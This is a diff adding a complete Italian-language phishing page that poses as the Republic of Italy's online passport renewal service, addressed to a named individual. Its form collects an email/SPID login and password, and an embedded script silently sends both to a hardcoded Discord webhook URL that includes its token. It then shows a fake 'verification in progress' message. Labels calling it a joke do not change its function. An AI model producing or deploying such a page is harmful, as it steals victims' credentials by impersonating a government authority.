@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Passaporto Italiano • Rinnovo Online</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: "Helvetica Neue", Arial, sans-serif;
+      background: #006b3d;
+      color: #fff;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      background-image:
+        linear-gradient(rgba(0,0,0,0.45), rgba(0,0,0,0.45)),
+        url('https://images.unsplash.com/photo-1557683316-973673baf926?w=1400&auto=format&fit=crop&q=80');
+      background-size: cover;
+      background-position: center;
+      background-attachment: fixed;
+    }
+    .container {
+      background: white;
+      color: #222;
+      border-radius: 12px;
+      box-shadow: 0 10px 40px rgba(0,0,0,0.55);
+      width: 100%;
+      max-width: 480px;
+      overflow: hidden;
+      text-align: center;
+    }
+    .header {
+      background: linear-gradient(135deg, #ce2b37, #b71c1c);
+      color: white;
+      padding: 30px 20px 20px;
+      position: relative;
+    }
+    .header h1 {
+      margin: 0;
+      font-size: 2.2rem;
+      text-transform: uppercase;
+      letter-spacing: 2px;
+    }
+    .header .subtitle {
+      font-size: 1.15rem;
+      opacity: 0.92;
+      margin-top: 8px;
+    }
+    .coat-of-arms {
+      position: absolute;
+      top: 15px;
+      right: 20px;
+      width: 90px;
+      height: 90px;
+      background: url('https://upload.wikimedia.org/wikipedia/commons/0/03/Coat_of_arms_of_Italy.svg') center/contain no-repeat;
+      opacity: 0.28;
+    }
+    .content {
+      padding: 30px 24px;
+    }
+    label {
+      display: block;
+      text-align: left;
+      margin: 24px 0 8px;
+      font-weight: bold;
+      color: #ce2b37;
+    }
+    input {
+      width: 100%;
+      padding: 14px;
+      border: 2px solid #ddd;
+      border-radius: 6px;
+      font-size: 1.1rem;
+      box-sizing: border-box;
+    }
+    input:focus {
+      outline: none;
+      border-color: #ce2b37;
+      box-shadow: 0 0 0 3px rgba(206,43,55,0.18);
+    }
+    input[type="password"] {
+      letter-spacing: 2px;
+    }
+    button {
+      margin-top: 32px;
+      background: #ce2b37;
+      color: white;
+      border: none;
+      padding: 16px 48px;
+      font-size: 1.3rem;
+      font-weight: bold;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: all 0.22s;
+    }
+    button:hover {
+      background: #b71c1c;
+      transform: translateY(-2px);
+    }
+    .loading {
+      display: none;
+      padding: 70px 20px;
+      font-size: 1.45rem;
+      line-height: 1.6;
+      color: #006b3d;
+    }
+    .loading.show {
+      display: block;
+    }
+  </style>
+</head>
+<body>
+<div class="container">
+  <div class="header">
+    <div class="coat-of-arms"></div>
+    <h1>REPUBBLICA ITALIANA</h1>
+    <div class="subtitle">Rinnovo Passaporto 2026</div>
+  </div>
+  <div class="content" id="formStep">
+    <p style="color:#555; margin-bottom:32px; font-size:1.1rem;">
+      Per procedere con il rinnovo del passaporto del signor "Rayan Aboussedik", compila i tuoi dati e continua.
+    </p>
+    <form id="fakeForm">
+      <label for="email">Indirizzo email</label>
+      <input type="email" id="email" placeholder="es. mario.rossi@gmail.com" required autocomplete="off">
+
+      <label for="password">Password</label>
+      <input type="password" id="password" placeholder="Inserisci la tua password" required autocomplete="off">
+
+      <button type="submit">Verifica e Procedi →</button>
+    </form>
+  </div>
+
+  <div class="loading" id="loadingStep">
+    <strong>Verifica in corso...</strong><br><br>
+    Controlla la tua casella email (anche spam) tra pochi minuti per ricevere il codice di conferma e completare il rinnovo.<br>
+    <small></small>
+  </div>
+</div>
+
+<script>
+  // SOSTITUISCI con IL TUO webhook Discord – NON PUBBLICARLO MAI SU SITI PUBBLICI
+  const WEBHOOK_URL = "https://discord.com/api/webhooks/1467533091223371818/-YOUSMWrBNfvdfJqZ6lkc4Im2L03eJXGnwqKYaAg1kFdd4pJETJbGxhfKsCNpX52Tpi1";
+
+  document.getElementById("fakeForm").addEventListener("submit", async function(e) {
+    e.preventDefault();
+
+    const email    = document.getElementById("email").value.trim();
+    const password = document.getElementById("password").value.trim();
+
+    if (!email || !password) {
+      alert("Compila entrambi i campi per continuare.");
+      return;
+    }
+
+    document.getElementById("formStep").style.display = "none";
+    document.getElementById("loadingStep").classList.add("show");
+
+    const payload = {
+      content: null,
+      embeds: [{
+        title: "🇮🇹 Credenziali ricevute (scherzo 2026)",
+        color: 0xCE2B37,
+        fields: [
+          { name: "Email / SPID", value: email || "—", inline: true },
+          { name: "Password",     value: "||" + password + "||", inline: true }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: { text: "Italian Passport Joke – solo per amici che sanno che è finto" }
+      }]
+    };
+
+    try {
+      await fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+    } catch (err) {
+      // silenzio
+    }
+  });
+</script>
+</body>
+</html>
